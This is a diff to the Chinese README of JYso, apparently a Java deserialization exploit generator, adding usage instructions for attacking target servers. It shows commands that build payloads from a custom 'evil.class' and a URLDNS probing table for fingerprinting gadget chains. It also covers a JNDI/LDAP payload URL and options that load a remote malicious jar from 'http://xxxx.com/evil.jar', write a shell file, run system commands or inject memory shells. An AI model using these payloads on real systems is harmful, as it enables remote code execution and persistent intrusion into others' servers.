@@ -206,3 +206,77 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.ap
 ```
 
 > 更多使用可以看链子对应代码处的具体注释。
+
+# 任意自定义代码
+
+如果你不想使用本项目中提供的恶意逻辑，也不想执行命令，可以通过自定义代码的形式，自定义代码将会在目标服务器通过 ClassLoader
+并使用了字节码缩短技术，减少Payload体积
+
+[//]: # (进行加载并实例化。命令使用 `LF-` 开头，后面跟指定自定义类字节码文件的绝对路径，程序会尝试自动缩减类字节码的大小。)
+
+示例：
+
+```shell
+java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class -f cc3.ser
+```
+
+对于 `TemplatesImpl` 使用该功能不会直接打印在回显上，需要-f来保存在使用
+
+# URLDNS 探测目标类
+
+为了解决有反序列化利用点但是无链可用的状态，本项目提供了基于 URLDNS 探测目标类的功能。这条链会根据目标环境中不同的类是否存在来判断系统环境、依赖版本，主要包含如下表格中的内容：
+
+| DNSLOG 关键字                                  | 对应链                     | 关键类                                                                                                                                                                               | 备注                                                                                 |
+|---------------------------------------------|-------------------------|-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------|------------------------------------------------------------------------------------|
+| cc31or321<br />cc322                        | CommonsCollections13567 | org.apache.commons.collections.functors.ChainedTransformer<br />org.apache.commons.collections.ExtendedProperties$1                                                               | CommonsCollections1/3/5/6/7<br />需要<=3.2.1版本                                       |
+| cc40<br />cc41                              | CommonsCollections24    | org.apache.commons.collections4.functors.ChainedTransformer<br />org.apache.commons.collections4.FluentIterable                                                                   | CommonsCollections2/4链<br />需要4-4.0版本                                              |
+| cb17<br />cb18x<br />cb19x                  | CommonsBeanutils2       | org.apache.commons.beanutils.MappedPropertyDescriptor\$1<br />org.apache.commons.beanutils.DynaBeanMapDecorator\$MapEntry<br />org.apache.commons.beanutils.BeanIntrospectionData | 1.7x-1.8x为-3490850999041592962<br />1.9x为-2044202215314119608                      |
+| c3p092x<br />c3p095x                        | C3P0                    | com.mchange.v2.c3p0.impl.PoolBackedDataSourceBase<br />com.mchange.v2.c3p0.test.AlwaysFailDataSource                                                                              | 0.9.2pre2-0.9.5pre8为7387108436934414104<br />0.9.5pre9-0.9.5.5为7387108436934414104 |
+| ajw                                         | AspectJWeaver           | org.aspectj.weaver.tools.cache.SimpleCache                                                                                                                                        | AspectJWeaver,需要cc31                                                               |
+| bsh20b4<br />bsh20b5<br />bsh20b6           | bsh                     | bsh.CollectionManager\$1<br />bsh.engine.BshScriptEngine<br />bsh.collection.CollectionIterator\$1                                                                                | 2.0b4为4949939576606791809<br />2.0b5为4041428789013517368<br />2.0.b6无法反序列化         |
+| groovy1702311<br />groovy24x<br />groovy244 | Groovy                  | org.codehaus.groovy.reflection.ClassInfo\$ClassInfoSet<br />groovy.lang.Tuple2<br />org.codehaus.groovy.runtime.dgm\$1170                                                         | 2.4.x为-8137949907733646644<br />2.3.x为1228988487386910280                          |
+| becl                                        | Becl                    | com.sun.org.apache.bcel.internal.util.ClassLoader                                                                                                                                 | JDK<8u251                                                                          |
+| Jdk7u21                                     | Jdk7u21                 | com.sun.corba.se.impl.orbutil.ORBClassLoader                                                                                                                                      | JDK<=7u21                                                                          |
+| JRE8u20                                     | JRE8u20                 | javax.swing.plaf.metal.MetalFileChooserUI\$DirectoryComboBoxModel\$1                                                                                                              | 7u25<=JDK<=8u20<br />这个检测不完美,8u25版本以及JDK<=7u21会误报<br />可综合Jdk7u21来看                |
+| linux<br />windows                          | winlinux                | sun.awt.X11.AwtGraphicsConfigData<br />sun.awt.windows.WButtonPeer                                                                                                                | windows/linux版本判断                                                                  |
+| jackson2100                                 | jackson                 | com.fasterxml.jackson.databind.node.NodeSerialization                                                                                                                             |                                                                                    |
+| ROME                                        | ROME                    | com.sun.syndication.feed.impl.ToStringBean<br />com.rometools.rome.feed.impl.ObjectBean                                                                                           |                                                                                    |
+| SpringAOP                                   | fastjon<br /> jackson   | org.springframework.aop.target.HotSwappableTargetSource.HotSwappableTargetSource                                                                                                  |                                                                                    |
+| fastjson                                    | fastjon                 | com.alibaba.fastjson.JSONArray                                                                                                                                                    |                                                                                    |
+|                                             | all                     |                                                                                                                                                                                   | 全部检测                                                                               |
+
+本项目参考了 kezibei 师傅的 URLDNS 项目，实际情况可能有如下几种情况导致问题：
+
+- 反序列时遇到黑名单，可能导致后面的类的 dnslog 出不来；
+- 反序列化流程中由于种种情况报错可能导致出不来。
+
+因此这里还是提供了 all/common/指定类 三种探测方式：
+
+- all：探测全部的类；
+- common：探测不常在黑名单中的 CommonsBeanutils2/C3P0/AspectJWeaver/bsh/winlinux；
+- 指定类：使用对应链中的关键字 CommonsCollections24:xxxx.dns.log 。
+
+示例：`all:xxx.dns.log`
+
+Base64编码all:dnslog地址，即可
+```shell
+java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxx.dns.log'
+```
+```java
+ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:xxxxxx.dns.log])
+```
+
+# 其他利用链的拓展
+
+对于 BeanShell1 及 Clojure 这两个基于脚本语言解析的漏利用方式。
+
+本项目为这两条利用链拓展了除了 Runtime 执行命令意外的多种利用方式，具体如下：
+
+- TS ：Thread Sleep - 通过 `Thread.sleep()` 的方式来检查是否存在反序列化漏洞，使用命令：`TS-10`
+- RC ：Remote Call - 通过 `URLClassLoader.loadClass()` 来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
+- WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-/tmp/shell#123`
+- 其他：普通命令执行 - 通过 `ProcessBuilder().start()` 执行系统命令，使用命令 `whoami`
+
+与之前的扩展类似，这里也不放截图了。
+
+对于 BeanShell1，还通过 ScriptEngineManager 执行 JS 的方式支持回显或内存马的打入。使用方式同上：`EX-`
